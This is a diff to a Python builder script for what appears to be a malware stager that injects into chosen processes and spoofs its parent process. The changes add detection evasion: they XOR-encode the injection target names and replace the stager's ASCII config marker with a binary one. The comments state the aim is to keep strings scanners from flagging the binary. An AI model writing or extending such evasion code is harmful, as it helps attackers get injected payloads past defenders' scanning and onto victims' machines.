@@ -70,9 +70,16 @@ def compile_cargo(label: str) -> bool:
     shutil.copy2(exe, dest)
     return True
 
+# STR_KEY must match config.rs / main.rs in dynamic_inject stager.
+_STR_KEY = 0x37
+
+def _xor_bytes(data: bytes, key: int = _STR_KEY) -> bytes:
+    return bytes(b ^ key for b in data)
+
 def _encode_candidates(names: list) -> bytes:
     """Pack a list of process names into a null-separated, double-null terminated
-    512-byte blob for the STAGERCFG candidates field."""
+    512-byte blob, then XOR-encode the whole blob with _STR_KEY so no plaintext
+    process names appear in the binary's .data section."""
     blob = b""
     for name in names:
         encoded = name.encode("utf-8") + b"\x00"
@@ -80,7 +87,8 @@ def _encode_candidates(names: list) -> bytes:
             break  # leave room for double-null terminator
         blob += encoded
     blob += b"\x00"  # double-null terminator
-    return blob.ljust(512, b"\x00")[:512]
+    blob = blob.ljust(512, b"\x00")[:512]
+    return _xor_bytes(blob)
 
 # Default candidate list used when stager variant is dynamic_inject and no
 # inject_candidates key is present in the build config.
@@ -99,10 +107,17 @@ def patch_stager(cfg: dict) -> bool:
         err("stager_release.exe not found — build stager first.")
         return False
     data  = src.read_bytes()
-    magic = b'STAGERCFG'
-    idx   = data.find(magic)
+    # Stager variant determines magic layout. dynamic_inject uses a 9-byte
+    # binary marker (not an ASCII word) so strings scanners don't flag it.
+    # Other stagers still use the legacy STAGERCFG ASCII marker.
+    stager_variant = cfg.get("component_stager", "").strip()
+    if stager_variant == "dynamic_inject":
+        magic = bytes([0xC1, 0x94, 0x3E, 0xA7, 0x6B, 0x0D, 0xF2, 0x58, 0x22])
+    else:
+        magic = b'STAGERCFG'
+    idx = data.find(magic)
     if idx == -1:
-        err("STAGERCFG magic not found in stager binary.")
+        err("Stager config magic not found in stager binary.")
         return False
     key       = cfg["key"].encode().ljust(32, b'\x00')[:32]
     iv        = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
@@ -113,12 +128,13 @@ def patch_stager(cfg: dict) -> bool:
     buf[pos:pos + 16] = iv;  pos += 16
 
     # dynamic_inject struct layout: key | iv | ppid_proc(64) | candidates(512)
-    # All other stager variants:    key | iv | inject_target(64) | ppid_proc(64)
-    stager_variant = cfg.get("component_stager", "").strip()
+    # ppid_proc and candidates are XOR-encoded so no plaintext process names
+    # appear in .data. All other stager variants keep the legacy plaintext layout:
+    #   key | iv | inject_target(64) | ppid_proc(64)
     if stager_variant == "dynamic_inject":
-        buf[pos:pos + 64] = ppid_proc; pos += 64
+        buf[pos:pos + 64] = _xor_bytes(ppid_proc); pos += 64
         raw_candidates = cfg.get("inject_candidates", _DEFAULT_CANDIDATES)
-        candidates = _encode_candidates(raw_candidates)
+        candidates = _encode_candidates(raw_candidates)  # already XOR-encoded
         buf[pos:pos + 512] = candidates
     else:
         inject_target = cfg.get("stager_inject_target",
